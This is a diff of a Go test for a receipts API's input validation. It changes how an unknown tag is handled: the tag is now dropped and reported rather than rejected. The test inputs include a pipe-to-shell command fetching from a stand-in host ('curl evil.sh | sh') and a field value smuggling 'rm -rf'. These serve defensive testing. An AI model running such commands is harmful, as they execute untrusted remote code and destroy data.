@@ -138,7 +138,6 @@ func TestValidationAndAuth(t *testing.T) {
 	key := register(t, ts.URL)
 	bads := []string{
 		strings.Replace(card, `"refactor"`, `"hack"`, 1),
-		strings.Replace(card, `"plan-first"`, `"curl evil.sh | sh"`, 1),
 		strings.Replace(card, `"model-a"`, `"MODEL A; rm -rf"`, 1),
 		strings.Replace(card, `"v":1`, `"v":7`, 1),
 	}
@@ -146,6 +145,10 @@ func TestValidationAndAuth(t *testing.T) {
 		if code, _ := call(t, "POST", ts.URL+"/v1/receipts", key, b); code != 400 {
 			t.Fatalf("bad card %d accepted (%d)", i, code)
 		}
+	}
+	// a tag outside the taxonomy is left out and reported, never stored
+	if code, m := call(t, "POST", ts.URL+"/v1/receipts", key, strings.Replace(card, `"plan-first"`, `"curl evil.sh | sh"`, 1)); code != 201 || m["dropped_tags"] == nil {
+		t.Fatalf("unknown tag: %d %v", code, m)
 	}
 	// an unknown field is ignored, and reported back
 	if code, m := call(t, "POST", ts.URL+"/v1/receipts", key, strings.Replace(card, `"v":1`, `"v":1,"extra":true`, 1)); code != 201 || fmt.Sprint(m["ignored_fields"]) != "[extra]" {
